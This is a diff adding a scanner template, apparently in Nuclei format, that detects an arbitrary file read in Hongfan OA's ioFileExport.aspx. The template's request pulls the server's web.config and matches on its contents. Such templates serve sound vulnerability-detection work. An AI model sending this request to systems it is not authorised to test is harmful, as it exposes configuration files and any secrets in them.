@@ -1,0 +1,20 @@
+id: hongfan-ioffice-lfi
+info:
+  name: Hongfan OA ioFileExport.aspx - Arbitrary File Read
+  severity: medium
+  tags:
+  - hongfan
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/ioffice/prg/set/iocom/ioFileExport.aspx?url=/ioffice/web.config&filename={{filename}}.txt&ContentType=application/octet-stream'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body, "configSection") && contains(body, "iOfficeUpload")
+    - contains(header, "application/octet-stream")
+    condition: and
